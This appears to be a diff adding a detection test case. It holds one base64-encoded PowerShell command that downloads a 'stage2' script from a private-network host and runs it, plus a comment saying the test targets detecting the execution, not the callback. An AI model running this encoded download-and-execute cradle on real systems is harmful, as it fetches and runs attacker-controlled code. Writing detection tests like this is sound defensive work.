@@ -1,0 +1,2 @@
+powershell.exe -NoProfile -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQAwAC4AMQAwAC4AMQAwAC4ANgA2ADoAOAAwADgAMAAvAHMAdABhAGcAZQAyAC4AcABzADEAJwApAA==
+"ran encoded command (network call expected to fail, that's fine - we're catching the EXECUTION, not the callback)"
